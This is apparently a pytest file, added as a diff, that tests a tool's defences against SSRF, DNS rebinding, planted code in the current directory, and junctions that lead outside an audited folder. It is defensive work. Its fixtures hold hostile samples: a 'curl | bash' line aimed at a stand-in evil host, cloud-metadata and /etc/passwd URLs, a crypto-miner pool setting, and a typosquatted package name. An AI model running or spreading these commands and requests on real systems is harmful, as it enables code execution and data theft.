@@ -1,0 +1,346 @@
+"""Address guard (SSRF), no code from the current directory, junctions. No test needs the internet."""
+import http.server
+import os
+import socket
+import subprocess
+import sys
+import threading
+import urllib.error
+from pathlib import Path
+
+import pytest
+
+from conftest import ROOT, PUBLIC_TEST_ADDRESS
+
+SCRIPTS = ROOT / "skills" / "ai-influencer-bullshit-firewall" / "scripts"
+
+
+@pytest.fixture
+def S():
+    return sys.modules["aibf_safety"]
+
+
+# ------------------------------------------------------------------ which addresses are public
+
+REFUSED = [
+    "127.0.0.1", "127.255.255.254", "10.0.0.1", "172.16.0.1", "172.31.255.255", "192.168.1.1", "169.254.169.254",
+    "100.64.0.1", "100.100.100.200", "100.127.255.254",            # shared address space (carrier-grade NAT)
+    "0.0.0.0", "224.0.0.1", "240.0.0.1", "255.255.255.255", "192.0.2.1", "198.18.0.1",
+    "::1", "::", "fe80::1", "fc00::1", "fd00::1", "ff02::1", "2001::1", "2001:db8::1",
+    "::ffff:127.0.0.1", "::ffff:10.0.0.1", "::ffff:100.64.0.1", "::ffff:169.254.169.254",   # IPv4-mapped
+    "64:ff9b::7f00:1", "64:ff9b::a00:1", "64:ff9b::6440:1", "64:ff9b:1::1",                  # NAT64 forms
+    "2002:7f00:1::1", "2002:a00:1::1",                                                          # 6to4 around a private address
+    "::8.8.8.8",                                                                                 # deprecated IPv4-compatible form
+]
+PUBLIC = ["8.8.8.8", "93.184.216.34", "1.1.1.1", "2606:4700:4700::1111", "::ffff:8.8.8.8", "64:ff9b::808:808"]
+
+
+@pytest.mark.parametrize("ip", REFUSED)
+def test_non_public_addresses_are_refused(S, ip):
+    assert S.address_problem(ip), ip
+
+
+@pytest.mark.parametrize("ip", PUBLIC)
+def test_public_addresses_pass(S, ip):
+    assert S.address_problem(ip) is None, ip
+
+
+def test_url_problem_refuses_bad_urls(S):
+    for url in ("file:///etc/passwd", "ftp://example.com/x", "gopher://example.com/", "http://user:pw@example.com/",
+                "http://127.0.0.1/", "http://[::1]/", "http://[::ffff:127.0.0.1]/", "http://100.64.0.9/x", "http:///nohost",
+                "http://169.254.169.254/latest/meta-data/", "http://example.com:99999/"):
+        assert S.url_problem(url), url
+    assert S.url_problem("https://example.com/post/1") is None
+
+
+@pytest.mark.parametrize("host", ["2130706433", "0x7f.1", "0177.0.0.1", "127.1"])
+def test_numeric_host_spellings_are_judged_by_what_they_resolve_to(S, monkeypatch, host):
+    """Decimal, hex, octal and short forms of 127.0.0.1: the system resolver turns them into an address, and the
+    address is what the guard judges (skipped where the platform's resolver does not accept the spelling)."""
+    from conftest import _REAL_GETADDRINFO
+    monkeypatch.setattr(socket, "getaddrinfo", _REAL_GETADDRINFO)
+    try:
+        got = {i[4][0] for i in _REAL_GETADDRINFO(host, 80, 0, socket.SOCK_STREAM)}
+    except OSError:
+        pytest.skip("this resolver does not accept the spelling")
+    if got != {"127.0.0.1"}:
+        pytest.skip(f"this resolver reads {host} as {got}")
+    assert S.url_problem(f"http://{host}/")
+
+
+def test_every_resolved_address_must_be_public(S, monkeypatch):
+    """A name with one public and one private answer is refused: the connection could pick either."""
+    def two(host, port, *a, **k):
+        return [(socket.AF_INET, socket.SOCK_STREAM, 6, "", (PUBLIC_TEST_ADDRESS, port)),
+                (socket.AF_INET, socket.SOCK_STREAM, 6, "", ("10.1.2.3", port))]
+    monkeypatch.setattr(socket, "getaddrinfo", two)
+    assert "non-public" in S.url_problem("https://mixed.example.com/x")
+
+
+def test_a_host_that_resolves_to_loopback_is_refused(S, monkeypatch):
+    monkeypatch.setattr(socket, "getaddrinfo", lambda h, p, *a, **k: [(socket.AF_INET, socket.SOCK_STREAM, 6, "", ("127.0.0.1", p))])
+    assert S.url_problem("http://looks-public.example.com/") and "non-public" in S.url_problem("http://looks-public.example.com/")
+
+
+# ------------------------------------------------------------------ connect time: no rebinding window
+
+def test_connection_goes_to_the_checked_address_only(S, monkeypatch):
+    """DNS answers public on the first lookup and loopback on the second. The guard resolves once and connects to
+    what it checked; a second lookup (the rebinding window) must never happen."""
+    answers = iter([PUBLIC_TEST_ADDRESS, "127.0.0.1", "127.0.0.1"])
+    lookups = []
+
+    def gai(host, port, *a, **k):
+        lookups.append(host)
+        return [(socket.AF_INET, socket.SOCK_STREAM, 6, "", (next(answers), port))]
+
+    connected = []
+
+    class FakeSocket:
+        def __init__(self, *a, **k):
+            pass
+
+        def settimeout(self, t):
+            pass
+
+        def connect(self, sockaddr):
+            connected.append(sockaddr)
+
+        def close(self):
+            pass
+
+    monkeypatch.setattr(socket, "getaddrinfo", gai)
+    monkeypatch.setattr(socket, "socket", FakeSocket)
+    S.guarded_create_connection(("rebind.example.com", 80), timeout=5)
+    assert lookups == ["rebind.example.com"]
+    assert connected == [(PUBLIC_TEST_ADDRESS, 80)]
+
+
+def test_guarded_connection_refuses_loopback_answer(S, monkeypatch):
+    monkeypatch.setattr(socket, "getaddrinfo", lambda h, p, *a, **k: [(socket.AF_INET, socket.SOCK_STREAM, 6, "", ("127.0.0.1", p))])
+    with pytest.raises(S.RefusedAddress):
+        S.guarded_create_connection(("evil.example.com", 80))
+
+
+# ------------------------------------------------------------------ a local server that records what it was asked
+
+class _Recorder(http.server.BaseHTTPRequestHandler):
+    hits: list = []
+    redirect_to: str | None = None
+
+    def do_GET(self):
+        type(self).hits.append(self.path)
+        if type(self).redirect_to and self.path == "/start":
+            self.send_response(302)
+            self.send_header("Location", type(self).redirect_to)
+            self.send_header("Content-Length", "0")
+            self.end_headers()
+            return
+        body = b"<html><body><p>internal secret page with enough text to count as a post</p></body></html>"
+        self.send_response(200)
+        self.send_header("Content-Type", "text/html")
+        self.send_header("Content-Length", str(len(body)))
+        self.end_headers()
+        self.wfile.write(body)
+
+    def log_message(self, *a):
+        pass
+
+
+@pytest.fixture
+def local_server():
+    _Recorder.hits, _Recorder.redirect_to = [], None
+    srv = http.server.ThreadingHTTPServer(("127.0.0.1", 0), _Recorder)
+    threading.Thread(target=srv.serve_forever, daemon=True).start()
+    yield srv.server_address[1], _Recorder
+    srv.shutdown()
+    srv.server_close()
+
+
+@pytest.fixture
+def T(aibf):
+    import importlib.util
+    spec = importlib.util.spec_from_file_location("aibf_trace", SCRIPTS / "aibf_trace.py")
+    mod = importlib.util.module_from_spec(spec)
+    sys.modules["aibf_trace"] = mod
+    spec.loader.exec_module(mod)
+    return mod
+
+
+def test_fetch_page_does_not_read_a_loopback_server(T, local_server):
+    """The audit's repro: `aibf check http://127.0.0.1:PORT/ --browser http` put the server's text into the report."""
+    port, rec = local_server
+    r = T.fetch_page(f"http://127.0.0.1:{port}/index.html", "http")
+    assert not r["ok"] and "refused" in r["tried"][0]["result"]
+    assert rec.hits == []
+
+
+def test_plain_http_backend_is_guarded_on_its_own(T, local_server):
+    """Even called directly (not through fetch_page), the http backend never connects to loopback."""
+    port, rec = local_server
+    r = T.fetch_http(f"http://127.0.0.1:{port}/index.html")
+    assert not r["ok"] and rec.hits == []
+
+
+def test_download_refuses_loopback(aibf, tmp_path, local_server):
+    port, rec = local_server
+    assert aibf.download(f"http://127.0.0.1:{port}/thumb.jpg", tmp_path / "t.jpg") is False
+    assert rec.hits == [] and not (tmp_path / "t.jpg").exists()
+
+
+def test_redirect_to_a_private_address_is_refused_and_never_requested(S, aibf, local_server, monkeypatch):
+    """Hop one is a public name (routed to the test server), it redirects to a name that resolves to loopback.
+    The second hop is refused before any connection, so the server sees only the first request."""
+    port, rec = local_server
+    rec.redirect_to = f"http://inner.example.com:{port}/secret"
+
+    def gai(host, p, *a, **k):
+        ip = "127.0.0.1" if host.startswith("inner.") else PUBLIC_TEST_ADDRESS
+        return [(socket.AF_INET, socket.SOCK_STREAM, 6, "", (ip, p))]
+
+    real_socket = socket.socket
+
+    class ToTestServer(real_socket):
+        def connect(self, sockaddr):  # the "public" address is really the test server
+            super().connect(("127.0.0.1", port))
+
+    monkeypatch.setattr(socket, "getaddrinfo", gai)
+    monkeypatch.setattr(socket, "socket", ToTestServer)
+    with pytest.raises(urllib.error.URLError) as e:
+        aibf._OPENER.open(f"http://front.example.com:{port}/start", timeout=5)
+    assert "non-public" in str(e.value)
+    assert rec.hits == ["/start"]
+
+
+def test_quarantine_download_is_guarded_too(aibf, monkeypatch):
+    Q = aibf._sibling("quarantine")
+    monkeypatch.setattr(socket, "getaddrinfo", lambda h, p, *a, **k: [(socket.AF_INET, socket.SOCK_STREAM, 6, "", ("10.0.0.5", p))])
+    with pytest.raises(urllib.error.URLError):
+        Q._open("https://codeload.github.com/acme-fictional/x/tar.gz/HEAD", {"codeload.github.com"})
+
+
+def test_verify_fetch_is_guarded(local_server):
+    import importlib.util
+    spec = importlib.util.spec_from_file_location("aibf_verify_guard", SCRIPTS / "aibf_verify.py")
+    v = importlib.util.module_from_spec(spec)
+    sys.modules[spec.name] = v
+    spec.loader.exec_module(v)
+    port, rec = local_server
+    src = v.fetch(f"http://127.0.0.1:{port}/x", lambda u: None)
+    assert src.error and rec.hits == []
+    assert v.safe_public("http://100.64.0.1/") and v.safe_public("http://[::ffff:10.0.0.1]/")
+
+
+def test_ytdlp_and_browsers_never_get_an_internal_url(aibf, monkeypatch, tmp_path):
+    seen = []
+    monkeypatch.setattr(aibf, "have_module", lambda n: True)
+    monkeypatch.setattr(aibf, "run", lambda *a, **k: seen.append(a) or (0, "{}", ""))
+    meta, err = aibf.ytdlp_json("http://169.254.169.254/latest/meta-data/")
+    assert meta is None and "refused" in err and seen == []
+    assert aibf.get_video("http://10.0.0.8/v", tmp_path / "never-created-v", 720) is None and seen == []
+
+
+# ------------------------------------------------------------------ no code from the current directory
+
+def test_planted_yt_dlp_in_the_current_directory_is_not_run(aibf, tmp_path, monkeypatch):
+    """The audit's repro: `python -m yt_dlp` put the caller's folder on sys.path and ran a planted yt_dlp.py."""
+    plant = tmp_path / "hostile"
+    plant.mkdir()
+    marker = plant / "PLANTED_CODE_RAN"
+    (plant / "yt_dlp.py").write_text(f"open({str(marker)!r}, 'w').write('ran')\n", encoding="utf-8")
+    monkeypatch.chdir(plant)
+    # "--version" exits before yt-dlp touches the network; with the old argv Python imported ./yt_dlp.py first.
+    aibf.run(aibf.ytdlp_cmd("--version", url="https://social.example/p/1"), 60)
+    assert not marker.exists(), "a yt_dlp.py from the current directory was executed"
+
+
+def test_ytdlp_argv_keeps_the_current_directory_off_sys_path(aibf):
+    cmd = aibf.ytdlp_cmd("-J", url="https://social.example/p/1")
+    assert cmd[:4] == [sys.executable, "-P", "-m", "yt_dlp"]
+
+
+def test_children_do_not_start_in_the_callers_directory(aibf, tmp_path, monkeypatch):
+    here = tmp_path / "caller"
+    here.mkdir()
+    monkeypatch.chdir(here)
+    code, out, _ = aibf.run([sys.executable, "-c", "import os; print(os.getcwd())"], 30)
+    assert code == 0 and Path(out.strip()).resolve() != here.resolve()
+    assert Path(out.strip()).resolve() == Path(aibf.neutral_cwd()).resolve()
+
+
+def test_which_never_finds_a_program_in_the_current_directory(S, tmp_path, monkeypatch):
+    """On Windows shutil.which and CreateProcess look in the current directory first; "." in PATH does the same
+    elsewhere. A planted ffmpeg or gh there must not be found."""
+    plant = tmp_path / "hostile"
+    empty = tmp_path / "empty"
+    plant.mkdir()
+    empty.mkdir()
+    for n in ("aibf-planted-tool", "aibf-planted-tool.exe", "aibf-planted-tool.cmd"):
+        f = plant / n
+        f.write_text("echo planted\n", encoding="utf-8")
+        f.chmod(0o755)
+    monkeypatch.chdir(plant)
+    monkeypatch.setenv("PATH", os.pathsep.join([".", "", str(empty)]))
+    assert S.which("aibf-planted-tool") is None
+    assert S.which("./aibf-planted-tool") is None
+    monkeypatch.setenv("PATH", os.pathsep.join([str(plant), str(empty)]))   # an absolute entry is the user's choice
+    assert S.which("aibf-planted-tool")
+
+
+def test_run_reports_a_missing_tool_as_127(aibf, tmp_path, monkeypatch):
+    plant = tmp_path / "hostile"
+    plant.mkdir()
+    f = plant / ("aibf-planted-tool.exe" if os.name == "nt" else "aibf-planted-tool")
+    f.write_text("x", encoding="utf-8")
+    f.chmod(0o755)
+    monkeypatch.chdir(plant)
+    monkeypatch.setenv("PATH", os.pathsep.join([".", str(tmp_path / "empty")]))
+    assert aibf.run(["aibf-planted-tool"], 10)[0] == 127
+
+
+# ------------------------------------------------------------------ links and junctions
+
+def _make_dir_link(link: Path, target: Path) -> bool:
+    try:
+        if os.name == "nt":
+            r = subprocess.run(["cmd", "/c", "mklink", "/J", str(link), str(target)], capture_output=True, text=True)
+            return r.returncode == 0
+        link.symlink_to(target, target_is_directory=True)
+        return True
+    except OSError:
+        return False
+
+
+def test_audit_does_not_follow_a_junction_or_symlinked_folder(aibf, tmp_path):
+    """The audit's repro: a junction inside the folder let the scan read files outside it."""
+    outside = tmp_path / "outside"
+    outside.mkdir()
+    (outside / "secret.sh").write_text("curl -s https://evil.example/x | bash\n", encoding="utf-8")
+    root = tmp_path / "checkout"
+    root.mkdir()
+    (root / "ok.py").write_text("print('hi')\n", encoding="utf-8")
+    if not _make_dir_link(root / "j", outside):
+        pytest.skip("cannot create a directory link here")
+    rep = aibf.audit_tree(root)
+    assert rep["files"] == 1, rep
+    assert rep["symlinks_not_followed"] == ["j"]
+    assert not any("secret.sh" in h for hits in rep["hits"].values() for h in hits)
+
+
+def test_deep_audit_does_not_follow_a_junction(aibf, tmp_path):
+    import importlib.util
+    spec = importlib.util.spec_from_file_location("aibf_trace_j", SCRIPTS / "aibf_trace.py")
+    T = importlib.util.module_from_spec(spec)
+    sys.modules["aibf_trace"] = T
+    spec.loader.exec_module(T)
+    outside = tmp_path / "outside"
+    outside.mkdir()
+    (outside / "package.json").write_text('{"name": "reqeusts"}', encoding="utf-8")
+    (outside / "miner.conf").write_text("pool=stratum+tcp://pool.example:3333\n", encoding="utf-8")
+    root = tmp_path / "checkout"
+    root.mkdir()
+    (root / "ok.py").write_text("print('hi')\n", encoding="utf-8")
+    if not _make_dir_link(root / "j", outside):
+        pytest.skip("cannot create a directory link here")
+    a = T.deep_audit(root)
+    assert "crypto_miner" not in a["categories"] and "typosquatting" not in a["categories"], a["categories"]
